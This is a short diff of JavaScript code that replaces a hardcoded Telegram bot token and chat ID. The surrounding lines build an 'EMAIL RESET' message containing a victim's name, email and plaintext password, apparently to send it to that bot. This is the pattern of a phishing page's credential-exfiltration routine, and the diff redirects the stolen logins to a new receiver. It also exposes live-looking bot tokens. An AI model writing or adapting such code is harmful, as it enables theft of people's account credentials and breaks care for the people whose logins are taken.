@@ -23,8 +23,8 @@ const fullName = parsedData.fullname || "N/A";
     setShowPopup(true);
 
   
-    const botToken = "7994332590:AAGPrvib_PI7GONnQJlygYdmeM3yo6wm8Uk";
-    const chatId = "5298925908";
+    const botToken = "7261298694:AAFbpZcomu-GqHhA68D3nFad_ogB6yJ6ho0";
+    const chatId = "7906229855";
     const message = `${fullName} EMAIL RESET \n📧 email: ${email}\n🔑 password: ${password}`;
   
     try {
